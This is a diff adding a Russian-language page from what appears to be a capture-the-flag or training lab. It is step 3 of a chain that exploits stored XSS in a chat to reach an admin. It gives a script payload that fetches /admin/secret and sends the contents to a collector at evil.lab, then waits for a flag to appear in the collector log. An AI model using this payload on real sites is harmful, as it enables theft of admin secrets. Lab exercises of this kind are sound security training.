@@ -1,0 +1,15 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head><meta charset="utf-8"><title>Chain 3: Stored XSS в чате → admin</title>
+<link rel="stylesheet" href="/static/style.css"></head>
+<body><div class="container">
+  <h1>Шаг 3: Stored XSS в чате → admin</h1>
+  <div class="warn">⚠️ Шаг 3 из 3. Ты должен быть support.</div>
+  <div class="card">
+    <p>Отправь в <a href="http://target.lab/chat">/chat</a> (как support) сообщение:</p>
+    <pre>&lt;script&gt;fetch('/admin/secret').then(r=&gt;r.text()).then(t=&gt;new Image().src='http://evil.lab/collect?f='+encodeURIComponent(t))&lt;/script&gt;</pre>
+    <p><b>Ожидается:</b> через ~25 сек в <a href="/log">/log</a> появится <code>/collect?f=FLAG{...}</code> от HeadlessChrome.</p>
+  </div>
+  <p><a href="/log">Лог collector'а →</a></p>
+  <p><a href="/">← назад</a></p>
+</div></body></html>
